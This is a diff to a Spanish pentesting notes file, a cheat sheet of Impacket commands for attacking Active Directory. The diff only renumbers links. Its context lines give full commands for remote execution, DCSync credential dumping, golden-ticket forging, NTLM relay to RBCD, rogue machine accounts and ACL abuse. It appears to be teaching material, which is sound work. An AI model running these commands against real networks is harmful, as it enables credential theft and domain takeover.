@@ -6,7 +6,7 @@ tags:
 Descripción: "Referencia de los scripts de impacket que más se usan: los *exec, secretsdump, roasting/tickets y las escrituras en AD (rbcd, dacledit, addcomputer)"
 Fecha de actualización: 2026-11-23
 Nota previa: "[[00 - impacket - la suite y cómo opera]]"
-Nota siguiente: ""
+Nota siguiente: "[[02 - ntlmrelayx - la navaja del relay NTLM]]"
 Area: "[[impacket.base|impacket]]"
 ---
 
@@ -22,7 +22,7 @@ $ impacket-atexec   corp.local/admin@10.0.0.6 'whoami' # tarea programada (4698)
 $ impacket-dcomexec corp.local/admin@10.0.0.6          # DCOM (MMC20/ShellWindows)
 ```
 
-<mark style="background: #FF5582A6;">`wmiexec` es el que menos rastro deja</mark> de los interactivos (no crea servicio); `psexec` da SYSTEM pero enciende el `7045`. Comparativa de huella en [[44 - Movimiento lateral]].
+<mark style="background: #FF5582A6;">`wmiexec` es el que menos rastro deja</mark> de los interactivos (no crea servicio); `psexec` da SYSTEM pero enciende el `7045`. Comparativa de huella en [[46 - Movimiento lateral]].
 
 # Volcado de secretos — secretsdump
 
@@ -33,7 +33,7 @@ $ impacket-secretsdump -just-dc-user corp.local/krbtgt corp.local/admin@dc01   #
 $ impacket-secretsdump -sam sam.hiv -security sec.hiv -system sys.hiv LOCAL      # offline desde hives
 ```
 
-`-just-dc` **es** DCSync por red ([[31 - DCSync]]); `-just-dc-user krbtgt` es el paso previo al golden ticket.
+`-just-dc` **es** DCSync por red ([[33 - DCSync]]); `-just-dc-user krbtgt` es el paso previo al golden ticket.
 
 # Kerberos — roasting, pedir y forjar
 
@@ -46,22 +46,22 @@ $ impacket-ticketer -nthash <krbtgt> -domain-sid <SID> -domain corp.local Admini
 $ impacket-ticketConverter ticket.kirbi ticket.ccache                         # .kirbi ↔ .ccache
 ```
 
-<mark style="background: #8000E1A6;">`getST` es la pieza de la delegación desde Linux</mark>: hace S4U2Self+S4U2Proxy en un comando; con `-altservice` reescribe la clase de servicio ([[34 - Delegación restringida (constrained)]]).
+<mark style="background: #8000E1A6;">`getST` es la pieza de la delegación desde Linux</mark>: hace S4U2Self+S4U2Proxy en un comando; con `-altservice` reescribe la clase de servicio ([[36 - Delegación restringida (constrained)]]).
 
 # Escrituras en AD — relay y objetos
 
 ```shell-session
-$ impacket-ntlmrelayx -t ldaps://dc01 --delegate-access         # relay → RBCD → [[21 - NTLM Relay]]
+$ impacket-ntlmrelayx -t ldaps://dc01 --delegate-access         # relay → RBCD → [[23 - NTLM Relay]]
 $ impacket-addcomputer corp.local/user:Pass -computer-name 'EVIL$' -computer-pass 'P@ss'   # crea cuenta de equipo (MAQ)
 $ impacket-rbcd -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action write corp.local/user:Pass   # escribe RBCD
 $ impacket-dacledit -action write -rights FullControl -principal user -target 'TARGET$' corp.local/user:Pass
 $ impacket-owneredit -action write -new-owner user -target 'TARGET$' corp.local/user:Pass
 ```
 
-`addcomputer` + `rbcd` es la cadena RBCD manual ([[35 - Delegación basada en recursos (RBCD)]]); `dacledit`/`owneredit` materializan el abuso de ACLs desde Linux ([[30 - Tácticas de abuso de ACLs]]).
+`addcomputer` + `rbcd` es la cadena RBCD manual ([[37 - Delegación basada en recursos (RBCD)]]); `dacledit`/`owneredit` materializan el abuso de ACLs desde Linux ([[32 - Tácticas de abuso de ACLs]]).
 
 > [!warning]+ raiseChild: child → parent automático
-> `impacket-raiseChild corp.local/admin@child-dc` encadena **solo** el ataque de trust hijo→padre: DCSync del krbtgt del hijo → golden con el SID de Enterprise Admins → DA del bosque. Potente y **muy ruidoso**; entiéndelo paso a paso en [[55 - Ataque a trust hijo a padre]] antes de lanzarlo en un engagement.
+> `impacket-raiseChild corp.local/admin@child-dc` encadena **solo** el ataque de trust hijo→padre: DCSync del krbtgt del hijo → golden con el SID de Enterprise Admins → DA del bosque. Potente y **muy ruidoso**; entiéndelo paso a paso en [[57 - Ataque a trust hijo a padre]] antes de lanzarlo en un engagement.
 
 > [!info]+ Fuentes
 > [fortra/impacket — examples](https://github.com/fortra/impacket/tree/master/examples), [HackTricks — impacket](https://book.hacktricks.xyz/). Suite y autenticación en [[00 - impacket - la suite y cómo opera]].
